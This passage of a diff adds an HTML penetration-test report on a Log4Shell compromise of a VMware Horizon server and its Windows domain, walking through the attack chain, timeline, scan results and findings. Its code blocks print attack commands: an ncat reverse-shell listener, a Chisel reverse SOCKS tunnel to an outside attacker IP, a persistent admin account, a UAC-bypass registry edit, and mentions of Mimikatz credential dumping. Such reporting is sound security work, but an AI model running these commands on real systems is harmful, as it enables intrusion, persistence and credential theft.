+            full domain compromise, credential extraction, and deployment of advanced persistent threats (Cobalt Strike).
+        </p>
+    </div>
+</section>
+
+<!-- EXECUTIVE SUMMARY -->
+<section class="section" id="executive-summary">
+    <div class="section-header">
+        <div class="section-tag">02 / Executive Summary</div>
+        <h2>Executive Summary</h2>
+    </div>
+    <div class="card" style="border-left: 4px solid var(--critical);">
+        <div class="card-header">
+            <span class="card-title">Overall Risk Rating</span>
+            <span class="severity critical">CRITICAL</span>
+        </div>
+        <p style="color: var(--text-secondary); margin-bottom: 1rem;">
+            The penetration testing engagement revealed a <strong style="color: var(--text-primary);">critical compromise</strong> of the target infrastructure. 
+            The attacker successfully exploited CVE-2021-44228 (Log4Shell) in VMware Horizon to achieve Remote Code Execution, 
+            established persistent administrative access, deployed Cobalt Strike C2 infrastructure, and extracted NTLM password 
+            hashes for all domain accounts from Active Directory.
+        </p>
+        <p style="color: var(--text-secondary);">
+            The target network (<code style="background: var(--bg-secondary); padding: 0.2rem 0.5rem; border-radius: 4px; color: var(--accent-cyan);">delianguyun.local</code>) 
+            contains <strong>30+ endpoints</strong> including Domain Controllers, application servers, and workstations. 
+            The evidence demonstrates complete loss of confidentiality and integrity across the assessed environment.
+        </p>
+    </div>
+    <div class="three-col mt-3">
+        <div class="card">
+            <h4 style="color: var(--critical); margin-bottom: 0.75rem;">🔴 Key Findings</h4>
+            <ul style="color: var(--text-secondary); font-size: 0.9rem; padding-left: 1.2rem;">
+                <li>Log4Shell RCE on VMware Horizon Server</li>
+                <li>Cobalt Strike Beacon deployed as SYSTEM</li>
+                <li>Full Active Directory enumeration completed</li>
+                <li>NTLM hashes extracted via Mimikatz</li>
+                <li>Unauthorized local admin accounts created</li>
+            </ul>
+        </div>
+        <div class="card">
+            <h4 style="color: var(--high); margin-bottom: 0.75rem;">🟠 Business Impact</h4>
+            <ul style="color: var(--text-secondary); font-size: 0.9rem; padding-left: 1.2rem;">
+                <li>Complete credential exposure (50+ users)</li>
+                <li>Domain-wide lateral movement capability</li>
+                <li>Persistent C2 access undetected by Defender</li>
+                <li>Intel AMT exposed for out-of-band access</li>
+                <li>Legacy Python 2.7.11 with 30+ known CVEs</li>
+            </ul>
+        </div>
+        <div class="card">
+            <h4 style="color: var(--accent-cyan); margin-bottom: 0.75rem;">🔵 Immediate Actions</h4>
+            <ul style="color: var(--text-secondary); font-size: 0.9rem; padding-left: 1.2rem;">
+                <li>Isolate affected systems immediately</li>
+                <li>Reset all AD credentials enterprise-wide</li>
+                <li>Revoke all Kerberos tickets</li>
+                <li>Remove unauthorized accounts (ali, omar4)</li>
+                <li>Patch Log4j and VMware Horizon</li>
+            </ul>
+        </div>
+    </div>
+</section>
+
+<!-- SCOPE -->
+<section class="section" id="scope">
+    <div class="section-header">
+        <div class="section-tag">03 / Scope & Methodology</div>
+        <h2>Assessment Scope</h2>
+    </div>
+    <div class="two-col">
+        <div class="card">
+            <h4 style="color: var(--text-primary); margin-bottom: 1rem;">Target Infrastructure</h4>
+            <table style="font-size: 0.85rem;">
+                <tr><td style="border:none; padding:0.5rem 0;"><strong>Primary Target</strong></td><td style="border:none; padding:0.5rem 0; text-align:right;">223.94.85.25:2443</td></tr>
+                <tr><td style="border:none; padding:0.5rem 0;"><strong>Internal Gateway</strong></td><td style="border:none; padding:0.5rem 0; text-align:right;">192.168.11.6</td></tr>
+                <tr><td style="border:none; padding:0.5rem 0;"><strong>Domain</strong></td><td style="border:none; padding:0.5rem 0; text-align:right;">delianguyun.local</td></tr>
+                <tr><td style="border:none; padding:0.5rem 0;"><strong>DC Hostname</strong></td><td style="border:none; padding:0.5rem 0; text-align:right;">dc.delianguyun.local</td></tr>
+                <tr><td style="border:none; padding:0.5rem 0;"><strong>OS Family</strong></td><td style="border:none; padding:0.5rem 0; text-align:right;">Windows Server 2016 / Windows 10 LTSC</td></tr>
+            </table>
+        </div>
+        <div class="card">
+            <h4 style="color: var(--text-primary); margin-bottom: 1rem;">Methodology</h4>
+            <p style="color: var(--text-secondary); font-size: 0.9rem; margin-bottom: 0.75rem;">
+                <strong style="color: var(--accent-cyan);">PTES / OWASP / MITRE ATT&CK</strong>
+            </p>
+            <ul style="color: var(--text-secondary); font-size: 0.85rem; padding-left: 1.2rem;">
+                <li>Reconnaissance & OSINT</li>
+                <li>Vulnerability Scanning (Nmap NSE)</li>
+                <li>Exploitation (Log4Shell / CVE-2021-44228)</li>
+                <li>Post-Exploitation Enumeration</li>
+                <li>Active Directory Assessment</li>
+                <li>C2 Deployment Analysis</li>
+                <li>Credential Access & Dumping</li>
+            </ul>
+        </div>
+    </div>
+</section>
+
+<!-- ATTACK CHAIN -->
+<section class="section" id="attack-chain">
+    <div class="section-header">
+        <div class="section-tag">04 / Attack Chain</div>
+        <h2>Attack Chain Visualization</h2>
+        <p class="lead">Complete kill chain from initial access to credential extraction.</p>
+    </div>
+    <div class="attack-chain">
+        <div class="chain-step">
+            <div class="chain-icon">01</div>
+            <div class="chain-content">
+                <h4>Initial Access</h4>
+                <p>Exploitation of Log4Shell (CVE-2021-44228) in VMware Horizon Server via Log4jHorizon tool.</p>
+                <div class="evidence-ref">Evidence: E-01, E-02</div>
+            </div>
+        </div>
+        <div class="chain-step">
+            <div class="chain-icon">02</div>
+            <div class="chain-content">
+                <h4>Execution</h4>
+                <p>Remote Code Execution achieved. Reverse shell established via ncat on port 8080 from target IP 223.94.85.25.</p>
+                <div class="evidence-ref">Evidence: E-02</div>
+            </div>
+        </div>
+        <div class="chain-step">
+            <div class="chain-icon">03</div>
+            <div class="chain-content">
+                <h4>Persistence</h4>
+                <p>Creation of local administrator account "ali" and addition to Administrators group. Secondary account "omar4" observed.</p>
+                <div class="evidence-ref">Evidence: E-03, E-05, E-21</div>
+            </div>
+        </div>
+        <div class="chain-step">
+            <div class="chain-icon">04</div>
+            <div class="chain-content">
+                <h4>Defense Evasion</h4>
+                <p>Chisel reverse SOCKS5 tunnel deployed. Registry modification (LocalAccountTokenFilterPolicy) to bypass UAC remotely.</p>
+                <div class="evidence-ref">Evidence: E-04, E-06, E-07, E-08, E-30</div>
+            </div>
+        </div>
+        <div class="chain-step">
+            <div class="chain-icon">05</div>
+            <div class="chain-content">
+                <h4>Discovery</h4>
+                <p>Internal network scanning via proxychains. SMB enumeration, full port scans, and OS fingerprinting of 192.168.8.0/24.</p>
+                <div class="evidence-ref">Evidence: E-12, E-13, E-14, E-15, E-16, E-17</div>
+            </div>
+        </div>
+        <div class="chain-step">
+            <div class="chain-icon">06</div>
+            <div class="chain-content">
+                <h4>Active Directory Enumeration</h4>
+                <p>Full AD reconnaissance: 50+ users, 30+ computers, all groups exported to CSV reports via PowerShell.</p>
+                <div class="evidence-ref">Evidence: E-24, E-25, E-26, E-27, E-28</div>
+            </div>
+        </div>
+        <div class="chain-step">
+            <div class="chain-icon">07</div>
+            <div class="chain-content">
+                <h4>C2 Deployment</h4>
+                <p>Cobalt Strike stageless beacon deployed. Process running as NT AUTHORITY\SYSTEM with full persistence.</p>
+                <div class="evidence-ref">Evidence: E-29, E-30, E-31, E-32</div>
+            </div>
+        </div>
+        <div class="chain-step">
+            <div class="chain-icon">08</div>
+            <div class="chain-content">
+                <h4>Credential Access</h4>
+                <p>Hashdump and Mimikatz (sekurlsa::logonpasswords) executed. NTLM hashes extracted for all local accounts.</p>
+                <div class="evidence-ref">Evidence: E-33</div>
+            </div>
+        </div>
+        <div class="chain-step">
+            <div class="chain-icon">09</div>
+            <div class="chain-content">
+                <h4>Lateral Movement</h4>
+                <p>RDP connection established to 192.168.11.6 via proxychains using compromised credentials (CONN\ali).</p>
+                <div class="evidence-ref">Evidence: E-09, E-10, E-11</div>
+            </div>
+        </div>
+    </div>
+</section>
+
+<!-- TIMELINE -->
+<section class="section" id="timeline">
+    <div class="section-header">
+        <div class="section-tag">05 / Attack Timeline</div>
+        <h2>Chronological Timeline</h2>
+    </div>
+    <div class="timeline">
+        <div class="timeline-item critical">
+            <div class="timeline-time">T+0:00</div>
+            <div class="timeline-title">Reconnaissance & Service Discovery</div>
+            <div class="timeline-desc">Nmap service detection scans initiated against 192.168.8.119. VMware Horizon, PostgreSQL, Intel AMT, and SMB services identified.</div>
+        </div>
+        <div class="timeline-item critical">
+            <div class="timeline-time">T+0:15</div>
+            <div class="timeline-title">Log4Shell Exploitation</div>
+            <div class="timeline-desc">Log4jHorizon tool cloned and executed. JNDI injection payload delivered to VMware Horizon. Reverse shell callback received on ncat:8080.</div>
+        </div>
+        <div class="timeline-item high">
+            <div class="timeline-time">T+0:20</div>
+            <div class="timeline-title">Local Account Creation</div>
+            <div class="timeline-desc">PowerShell commands executed to create local user "ali" with password and add to Administrators group. Account set to never expire.</div>
+        </div>
+        <div class="timeline-item high">
+            <div class="timeline-time">T+0:25</div>
+            <div class="timeline-title">Tunnel Infrastructure</div>
+            <div class="timeline-desc">Chisel reverse SOCKS5 tunnel established (server:9090 ↔ client). ncat relay configured on port 7070 for proxychains integration.</div>
+        </div>
+        <div class="timeline-item high">
+            <div class="timeline-time">T+0:45</div>
+            <div class="timeline-title">Internal Network Scanning</div>
+            <div class="timeline-desc">Comprehensive internal scans via proxychains. SMB enumeration, full port scan (-p-), vulnerability scanning with NSE scripts executed.</div>
+        </div>
+        <div class="timeline-item high">
+            <div class="timeline-time">T+1:00</div>
+            <div class="timeline-title">Active Directory Enumeration</div>
+            <div class="timeline-desc">PowerShell ActiveDirectory module imported. Get-ADUser, Get-ADGroup, Get-ADComputer executed. Results exported to CSV files in AD_Reports directory.</div>
+        </div>
+        <div class="timeline-item critical">
+            <div class="timeline-time">T+1:30</div>
+            <div class="timeline-title">Cobalt Strike Deployment</div>
+            <div class="timeline-desc">Stageless x64 beacon generated in Cobalt Strike. Downloaded via certutil and executed. Beacon registered as SYSTEM process (PID 4320).</div>
+        </div>
+        <div class="timeline-item critical">
+            <div class="timeline-time">T+1:35</div>
+            <div class="timeline-title">Credential Dumping</div>
+            <div class="timeline-desc">hashdump executed via Beacon. Mimikatz sekurlsa::logonpasswords run. NTLM hashes for admin, Administrator, ali, Guest, omar4 extracted.</div>
+        </div>
+        <div class="timeline-item high">
+            <div class="timeline-time">T+2:00</div>
+            <div class="timeline-title">Lateral Movement via RDP</div>
+            <div class="timeline-desc">xfreerdp3 connection established through proxychains to 192.168.11.6:3389 using CONN\ali credentials. Interactive desktop access achieved.</div>
+        </div>
+    </div>
+</section>
+
+<!-- INITIAL ACCESS -->
+<section class="section" id="initial-access">
+    <div class="section-header">
+        <div class="section-tag">06 / Initial Access</div>
+        <h2>Initial Access — Log4Shell Exploitation</h2>
+        <p class="lead">The attacker leveraged CVE-2021-44228 (Log4Shell) to achieve unauthenticated Remote Code Execution against the VMware Horizon Server.</p>
+    </div>
+
+    <div class="card">
+        <div class="card-header">
+            <span class="card-title">Vulnerability: CVE-2021-44228</span>
+            <span class="severity critical">Critical</span>
+        </div>
+        <p style="color: var(--text-secondary); margin-bottom: 1rem;">
+            Apache Log4j2 JNDI features used in configuration, log messages, and parameters do not protect against attacker-controlled LDAP and other JNDI-related endpoints. 
+            An attacker who can control log messages or log message parameters can execute arbitrary code loaded from LDAP servers when message lookup substitution is enabled.
+        </p>
+        <div class="code-block">
+<span class="comment"># Log4jHorizon exploitation toolkit cloned from GitHub</span>
+<span class="cmd">git clone</span> <span class="arg">--recurse-submodules</span> https://github.com/puzzlepeaches/Log4jHorizon
+<span class="cmd">cd</span> Log4jHorizon/
+<span class="cmd">ls</span>  <span class="comment"># Dockerfile, README.md, exploit.py, requirements.txt, utils/</span>
+<span class="cmd">sudo apt install</span> <span class="arg">python3.12-venv</span>
+        </div>
+    </div>
+
+    <div class="evidence-block">
+        <div class="evidence-figure" onclick="openLightbox(0)">
+            <img src="images/E-01.png" alt="E-01 Log4jHorizon Toolkit" loading="lazy">
+            <div class="evidence-caption">
+                <div class="evidence-id">Evidence ID: E-01</div>
+                <div class="evidence-title">Figure 01 — Log4jHorizon Exploitation Toolkit</div>
+                <div class="evidence-desc">Cloning of Log4jHorizon repository including rogue-jndi submodule for JNDI injection payload delivery.</div>
+            </div>
+        </div>
+    </div>
+
+    <div class="card">
+        <div class="card-header">
+            <span class="card-title">Reverse Shell Establishment</span>
+            <span class="severity critical">Confirmed</span>
+        </div>
+        <p style="color: var(--text-secondary); margin-bottom: 1rem;">
+            A netcat listener was established on port 8080 to receive the reverse shell callback. The connection originated from 
+            <code style="color: var(--accent-cyan);">223.94.85.25:56300</code> and provided an interactive Windows command shell running within the 
+            VMware View Server context.
+        </p>
+        <div class="code-block">
+<span class="cmd">ncat -lvnp 8080</span>
+<span class="comment"># Connection received from 223.94.85.25:56300</span>
+<span class="comment"># Shell path: C:\Program Files\VMware\VMware View\Serverin&gt;</span>
+        </div>
+    </div>
+
+    <div class="evidence-block">
+        <div class="evidence-figure" onclick="openLightbox(1)">
+            <img src="images/E-02.png" alt="E-02 Reverse Shell" loading="lazy">
+            <div class="evidence-caption">
+                <div class="evidence-id">Evidence ID: E-02</div>
+                <div class="evidence-title">Figure 02 — Reverse Shell Callback</div>
+                <div class="evidence-desc">ncat listener on port 8080 receiving connection from target IP. Interactive Windows shell confirmed.</div>
+            </div>
+        </div>
+    </div>
+
+    <div class="card">
+        <h4 style="color: var(--text-primary); margin-bottom: 0.75rem;">Technical Analysis</h4>
+        <p style="color: var(--text-secondary); font-size: 0.9rem;">
+            The exploitation path confirms that the VMware Horizon instance was running a vulnerable version of Log4j2. 
+            The attacker used the Log4jHorizon framework which automates the creation of malicious JNDI LDAP referrals 
+            and marshals a reverse shell payload. The presence of the shell in <code style="color: var(--accent-cyan);">C:\Program Files\VMware\VMware View\Serverin</code> 
+            confirms the compromised process context was the Horizon Connection Server itself.
+        </p>
+    </div>
+</section>
+
+<!-- PERSISTENCE -->
+<section class="section" id="persistence">
+    <div class="section-header">
+        <div class="section-tag">07 / Persistence</div>
+        <h2>Persistence — Local Account Creation</h2>
+        <p class="lead">The attacker established persistent administrative access by creating local accounts and modifying group memberships.</p>
+    </div>
+
+    <div class="two-col">
+        <div class="card">
+            <div class="card-header">
+                <span class="card-title">Account: ali</span>
+                <span class="severity critical">Unauthorized Admin</span>
+            </div>
+            <div class="code-block">
+<span class="cmd">New-LocalUser</span> <span class="arg">-Name "ali"</span> <span class="arg">-Password $SecurePassword4</span> `
+  <span class="arg">-FullName "ali"</span> <span class="arg">-AccountNeverExpires</span>
+
+<span class="cmd">Add-LocalGroupMember</span> <span class="arg">-Group "Administrators"</span> <span class="arg">-Member "ali"</span>
+            </div>
+            <p style="color: var(--text-secondary); font-size: 0.85rem; margin-top: 0.75rem;">
+                Account created with non-expiring password and immediately elevated to the local Administrators group.
+            </p>
+        </div>
+        <div class="card">
+            <div class="card-header">
+                <span class="card-title">Account: omar4</span>
+                <span class="severity high">Unauthorized User</span>
+            </div>
+            <p style="color: var(--text-secondary); font-size: 0.9rem; margin-bottom: 1rem;">
+                Secondary unauthorized account "omar4" was identified during local user enumeration. 
+                This account was also observed in the credential dump phase, indicating it may have been created 
+                during the same engagement or represents prior unauthorized access.
+            </p>
+            <div class="code-block">
+<span class="cmd">net user</span>
+<span class="comment"># Accounts: admin, Administrator, ali, DefaultAccount, Guest, omar4</span>
+            </div>
+        </div>
+    </div>
+
+    <div class="evidence-block">
+        <div class="evidence-figure" onclick="openLightbox(2)">
+            <img src="images/E-03.png" alt="E-03 Account Creation" loading="lazy">
+            <div class="evidence-caption">
+                <div class="evidence-id">Evidence ID: E-03</div>
+                <div class="evidence-title">Figure 03 — Local Account Creation (PowerShell)</div>
+                <div class="evidence-desc">Execution of New-LocalUser and Add-LocalGroupMember to create persistent administrative account.</div>
+            </div>
+        </div>
+    </div>
+
+    <div class="evidence-block">
+        <div class="evidence-figure" onclick="openLightbox(4)">
+            <img src="images/E-05.png" alt="E-05 Account Creation Repeat" loading="lazy">
+            <div class="evidence-caption">
+                <div class="evidence-id">Evidence ID: E-05</div>
+                <div class="evidence-title">Figure 04 — Account Creation Confirmation</div>
+                <div class="evidence-desc">Repeated execution confirming account "ali" exists and is member of Administrators.</div>
+            </div>
+        </div>
+    </div>
+
+    <div class="evidence-block">
+        <div class="evidence-figure" onclick="openLightbox(20)">
+            <img src="images/E-21.png" alt="E-21 Local Users" loading="lazy">
+            <div class="evidence-caption">
+                <div class="evidence-id">Evidence ID: E-21</div>
+                <div class="evidence-title">Figure 05 — Local User Enumeration</div>
+                <div class="evidence-desc">net user and Get-LocalUser output showing all local accounts including unauthorized ali and omar4.</div>
+            </div>
+        </div>
+    </div>
+</section>
+
+<!-- DEFENSE EVASION -->
+<section class="section" id="defense-evasion">
+    <div class="section-header">
+        <div class="section-tag">08 / Defense Evasion</div>
+        <h2>Defense Evasion & Command and Control</h2>
+        <p class="lead">The attacker deployed tunneling infrastructure and modified system security settings to maintain covert access.</p>
+    </div>
+
+    <div class="card">
+        <div class="card-header">
+            <span class="card-title">Chisel Reverse SOCKS5 Tunnel</span>
+            <span class="severity high">C2 Infrastructure</span>
+        </div>
+        <p style="color: var(--text-secondary); margin-bottom: 1rem;">
+            Chisel was used to establish a reverse SOCKS5 tunnel, allowing the attacker to route traffic through the compromised host 
+            into the internal network as if physically present on the LAN.
+        </p>
+        <div class="two-col">
+            <div class="code-block">
+<span class="comment"># Attacker machine (server)</span>
+<span class="cmd">chisel server</span> <span class="arg">--socks5 --reverse -p 9090</span>
+<span class="comment"># Reverse tunneling enabled</span>
+<span class="comment"># Session#1: tun: proxy#R:127.0.0.1</span>
+            </div>
+            <div class="code-block">
+<span class="comment"># Compromised host (client)</span>
+<span class="cmd">.\chisel.exe client</span> 169.58.82.229:9090 R:socks
+<span class="comment"># Connected (Latency 293.0172ms)</span>
+            </div>
+        </div>
+    </div>
+
+    <div class="two-col">
+        <div class="evidence-block">
+            <div class="evidence-figure" onclick="openLightbox(5)">
+                <img src="images/E-06.png" alt="E-06 Chisel Client" loading="lazy">
+                <div class="evidence-caption">
+                    <div class="evidence-id">Evidence ID: E-06</div>
+                    <div class="evidence-title">Figure 06 — Chisel Client Connection</div>
+                    <div class="evidence-desc">Windows client connecting to attacker C2 server at 169.58.82.229:9090.</div>
+                </div>
+            </div>
+        </div>
+        <div class="evidence-block">
+            <div class="evidence-figure" onclick="openLightbox(6)">
+                <img src="images/E-07.png" alt="E-07 Chisel Server" loading="lazy">
+                <div class="evidence-caption">
+                    <div class="evidence-id">Evidence ID: E-07</div>
+                    <div class="evidence-title">Figure 07 — Chisel Server Listener</div>
+                    <div class="evidence-desc">Attacker-side Chisel server with reverse tunneling enabled and session established.</div>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <div class="card">
+        <div class="card-header">
+            <span class="card-title">Proxy Relay & Tool Transfer</span>
+            <span class="severity high">Living off the Land</span>
+        </div>
+        <div class="code-block">
+<span class="comment"># ncat relay for proxychains integration</span>
+<span class="cmd">ncat -l -p 7070</span> <span class="arg">-c "ncat 127.0.0.1 1080"</span> <span class="arg">--keep-open</span>
+
+<span class="comment"># Chisel downloaded using Windows-native BitsTransfer</span>
+<span class="cmd">Start-BitsTransfer</span> <span class="arg">-Source</span> "https://github.com/jpillora/chisel/..." `
+  <span class="arg">-Destination</span> "chisel.zip"
+        </div>
+    </div>
+
+    <div class="evidence-block">
+        <div class="evidence-figure" onclick="openLightbox(7)">
+            <img src="images/E-08.png" alt="E-08 ncat relay" loading="lazy">
+            <div class="evidence-caption">
+                <div class="evidence-id">Evidence ID: E-08</div>
+                <div class="evidence-title">Figure 08 — ncat Proxy Relay</div>
+                <div class="evidence-desc">ncat relay on port 7070 forwarding to Chisel SOCKS proxy on 127.0.0.1:1080.</div>
+            </div>
+        </div>
+    </div>
+
+    <div class="evidence-block">
+        <div class="evidence-figure" onclick="openLightbox(3)">
+            <img src="images/E-04.png" alt="E-04 BitsTransfer" loading="lazy">
+            <div class="evidence-caption">
+                <div class="evidence-id">Evidence ID: E-04</div>
+                <div class="evidence-title">Figure 09 — Tool Transfer via BitsTransfer</div>
+                <div class="evidence-desc">Start-BitsTransfer used to download Chisel binary from GitHub to compromised host.</div>
+            </div>
+        </div>
+    </div>
+
+    <div class="card" style="border-left: 4px solid var(--critical);">
+        <div class="card-header">
+            <span class="card-title">Registry Security Modification</span>
+            <span class="severity critical">UAC Bypass</span>
+        </div>
+        <p style="color: var(--text-secondary); margin-bottom: 1rem;">
+            The attacker modified the <code style="color: var(--accent-cyan);">LocalAccountTokenFilterPolicy</code> registry value to disable 
+            UAC remote restrictions. This allows local administrative accounts to receive full high-integrity tokens during remote authentication, 
+            effectively bypassing UAC for network-based attacks.
+        </p>
+        <div class="code-block">
+<span class="cmd">reg add</span> HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System `
+  <span class="arg">/v LocalAccountTokenFilterPolicy</span> <span class="arg">/t REG_DWORD</span> <span class="arg">/d 1</span> <span class="arg">/f</span>
+<span class="comment"># The operation completed successfully.</span>
+        </div>
+    </div>
+</section>
+
+<!-- INTERNAL NETWORK -->
+<section class="section" id="internal-network">
+    <div class="section-header">
+        <div class="section-tag">09 / Internal Network Discovery</div>
+        <h2>Internal Network Reconnaissance</h2>
+        <p class="lead">Comprehensive scanning of the internal subnet 192.168.8.0/24 revealed extensive attack surface across multiple services.</p>
+    </div>
+
+    <div class="card">
+        <div class="card-header">
+            <span class="card-title">Service Discovery — 192.168.8.119</span>
+            <span class="severity high">14 Open Ports</span>
+        </div>
+        <div class="table-wrap">
+            <table>
+                <thead>
+                    <tr>
+                        <th>Port</th>
+                        <th>State</th>
+                        <th>Service</th>
+                        <th>Version</th>
+                        <th>Risk</th>
+                    </tr>
+                </thead>
+                <tbody>
+                    <tr><td>135/tcp</td><td>open</td><td>msrpc</td><td>Microsoft Windows RPC</td><td><span class="severity medium">Medium</span></td></tr>
+                    <tr><td>139/tcp</td><td>open</td><td>netbios-ssn</td><td>Microsoft Windows netbios-ssn</td><td><span class="severity medium">Medium</span></td></tr>
+                    <tr><td>445/tcp</td><td>open</td><td>microsoft-ds</td><td>SMB</td><td><span class="severity high">High</span></td></tr>
+                    <tr><td>623/tcp</td><td>open</td><td>http</td><td>Intel AMT 12.0.94.2380</td><td><span class="severity high">High</span></td></tr>
+                    <tr><td>902/tcp</td><td>open</td><td>ssl/vmware-auth</td><td>VMware Auth Daemon 1.10</td><td><span class="severity medium">Medium</span></td></tr>
+                    <tr><td>912/tcp</td><td>open</td><td>vmware-auth</td><td>VMware Auth Daemon 1.0</td><td><span class="severity medium">Medium</span></td></tr>
+                    <tr><td>2179/tcp</td><td>open</td><td>vmrdp</td><td>VMware RDP</td><td><span class="severity medium">Medium</span></td></tr>
+                    <tr><td>5040/tcp</td><td>open</td><td>unknown</td><td>-</td><td><span class="severity low">Low</span></td></tr>
+                    <tr><td>5432/tcp</td><td>open</td><td>postgresql</td><td>PostgreSQL DB</td><td><span class="severity high">High</span></td></tr>
+                    <tr><td>5500/tcp</td><td>open</td><td>ssl/http</td><td>Oracle XML DB Enterprise</td><td><span class="severity medium">Medium</span></td></tr>
+                    <tr><td>8069/tcp</td><td>open</td><td>http</td><td>Werkzeug 0.9.4 (Python 2.7.11)</td><td><span class="severity critical">Critical</span></td></tr>
+                    <tr><td>8834/tcp</td><td>open</td><td>ssl/nessus-xmlrpc</td><td>Nessus XML-RPC</td><td><span class="severity medium">Medium</span></td></tr>
+                    <tr><td>16992/tcp</td><td>open</td><td>http</td><td>Intel AMT 12.0.94.2380</td><td><span class="severity high">High</span></td></tr>
+                    <tr><td>18640/tcp</td><td>open</td><td>tcpwrapped</td><td>-</td><td><span class="severity low">Low</span></td></tr>
+                </tbody>
+            </table>
+        </div>
+    </div>
+
+    <div class="two-col">
+        <div class="evidence-block">
+            <div class="evidence-figure" onclick="openLightbox(13)">
+                <img src="images/E-14.png" alt="E-14 Top 1000 Ports" loading="lazy">
+                <div class="evidence-caption">
+                    <div class="evidence-id">Evidence ID: E-14</div>
+                    <div class="evidence-title">Figure 10 — Top 1000 Port Scan</div>
+                    <div class="evidence-desc">Nmap -sV --top-ports 1000 revealing core services on target 192.168.8.119.</div>
+                </div>
+            </div>
+        </div>
+        <div class="evidence-block">
+            <div class="evidence-figure" onclick="openLightbox(14)">
+                <img src="images/E-15.png" alt="E-15 Aggressive Scan" loading="lazy">
+                <div class="evidence-caption">
+                    <div class="evidence-id">Evidence ID: E-15</div>
+                    <div class="evidence-title">Figure 11 — Aggressive Scan (-A)</div>
+                    <div class="evidence-desc">Comprehensive aggressive scan showing HTTP headers, certificates, and service details.</div>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <div class="two-col">
+        <div class="evidence-block">
+            <div class="evidence-figure" onclick="openLightbox(11)">
+                <img src="images/E-12.png" alt="E-12 SMB Scan" loading="lazy">
+                <div class="evidence-caption">
+                    <div class="evidence-id">Evidence ID: E-12</div>
+                    <div class="evidence-title">Figure 12 — SMB Enumeration</div>
+                    <div class="evidence-desc">proxychains nmap with smb-enum scripts against 192.168.8.0/24 subnet.</div>
+                </div>
+            </div>
+        </div>
+        <div class="evidence-block">
+            <div class="evidence-figure" onclick="openLightbox(12)">
+                <img src="images/E-13.png" alt="E-13 Full Port Scan" loading="lazy">
+                <div class="evidence-caption">
+                    <div class="evidence-id">Evidence ID: E-13</div>
+                    <div class="evidence-title">Figure 13 — Full Port Scan (-p-)</div>
+                    <div class="evidence-desc">Complete TCP port scan revealing 14 open ports including RPC, PostgreSQL, and Intel AMT.</div>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <div class="card">
+        <div class="card-header">
+            <span class="card-title">OS Fingerprinting & Network Topology</span>
+            <span class="severity medium">VMware Virtual Environment</span>
+        </div>
+        <p style="color: var(--text-secondary); margin-bottom: 1rem;">
+            Nmap OS detection identified the target as a VMware Player virtual NAT device running Microsoft Windows 
+            (XP SP3, Windows 7, or Windows Server 2012). Traceroute revealed a 2-hop network distance with an intermediate gateway at 192.168.18.2.
+        </p>
+        <div class="code-block">
+Device type: general purpose|specialized
+Running: Microsoft Windows XP|7|2012, VMware Player
+OS details: Microsoft Windows XP SP3 or Windows 7 or Windows Server 2012
+Network Distance: 2 hops
+TRACEROUTE:
+  1  2.11 ms  192.168.18.2
+  2  2.14 ms  DESKTOP-CCBTAIS.lan (192.168.8.119)
+        </div>
+    </div>
+
+    <div class="evidence-block">
+        <div class="evidence-figure" onclick="openLightbox(15)">
+            <img src="images/E-16.png" alt="E-16 OS Detection" loading="lazy">
+            <div class="evidence-caption">
+                <div class="evidence-id">Evidence ID: E-16</div>
+                <div class="evidence-title">Figure 14 — OS Detection & Traceroute</div>
+                <div class="evidence-desc">Nmap OS fingerprinting and traceroute results confirming virtualized Windows environment.</div>
+            </div>
+        </div>
+    </div>
+
+    <div class="card">
+        <div class="card-header">
+            <span class="card-title">SMB Share Enumeration</span>
+            <span class="severity high">Administrative Shares Exposed</span>
+        </div>
+        <p style="color: var(--text-secondary); margin-bottom: 1rem;">
+            SMB client enumeration via the Chisel tunnel revealed default administrative shares accessible with elevated credentials.
+        </p>
+        <div class="code-block">
+<span class="cmd">proxychains smbclient -L //127.0.0.1 -N</span>
+
+Sharename       Type      Comment
+---------       ----      -------
+ADMIN$          Disk      远程管理 (Remote Management)
+C$              Disk      默认共享 (Default Share)
+IPC$            IPC       远程 IPC (Remote IPC)
+        </div>
+    </div>
+
+    <div class="evidence-block">
+        <div class="evidence-figure" onclick="openLightbox(16)">
+            <img src="images/E-17.png" alt="E-17 SMB and Vuln Scan" loading="lazy">
+            <div class="evidence-caption">
+                <div class="evidence-id">Evidence ID: E-17</div>
+                <div class="evidence-title">Figure 15 — SMB Enumeration & Vulnerability Scan</div>
+                <div class="evidence-desc">smbclient share listing and Nmap NSE vulnerability scan initiation against target services.</div>
+            </div>
+        </div>
+    </div>
+</section>
+
+<!-- VULNERABILITIES -->
+<section class="section" id="vulnerabilities">
+    <div class="section-header">
+        <div class="section-tag">10 / Vulnerability Assessment</div>
+        <h2>Vulnerability Findings</h2>
+        <p class="lead">Automated vulnerability scanning identified multiple critical and high-severity issues across the assessed infrastructure.</p>
+    </div>
+
+    <div class="filter-bar">
+        <button class="filter-btn active" onclick="filterVulns('all')">All</button>
+        <button class="filter-btn" onclick="filterVulns('critical')">Critical</button>
+        <button class="filter-btn" onclick="filterVulns('high')">High</button>
+        <button class="filter-btn" onclick="filterVulns('medium')">Medium</button>
+        <button class="filter-btn" onclick="filterVulns('low')">Low</button>
+    </div>
+
+    <div class="search-box">
+        <input type="text" id="vulnSearch" placeholder="Search findings..." onkeyup="searchVulns()">
+    </div>
+
+    <div id="vulnContainer">
+        <div class="card vuln-card" data-severity="critical">
+            <div class="card-header">
+                <span class="card-title">CVE-2021-44228 — Log4Shell</span>
+                <span class="severity critical">Critical 10.0</span>
+            </div>
+            <p style="color: var(--text-secondary); font-size: 0.9rem; margin-bottom: 0.75rem;">
+                Apache Log4j2 JNDI features do not protect against attacker-controlled LDAP and other JNDI-related endpoints. 
+                Successful exploitation achieved Remote Code Execution on VMware Horizon Server.
+            </p>
+            <p style="color: var(--text-muted); font-size: 0.8rem;"><strong>Evidence:</strong> E-01, E-02 | <strong>Impact:</strong> Full system compromise</p>
+        </div>
+
+        <div class="card vuln-card" data-severity="critical">
+            <div class="card-header">
+                <span class="card-title">Python 2.7.11 — Multiple CVEs</span>
+                <span class="severity critical">Critical 10.0</span>
+            </div>
+            <p style="color: var(--text-secondary); font-size: 0.9rem; margin-bottom: 0.75rem;">
+                The Werkzeug HTTP server on port 8069 runs on Python 2.7.11 (end-of-life since January 2020). 
+                Vulnerability scanning identified 30+ known CVEs including buffer overflows, XML vulnerabilities, and code execution flaws.
+            </p>
+            <div class="code-block" style="font-size: 0.8rem;">
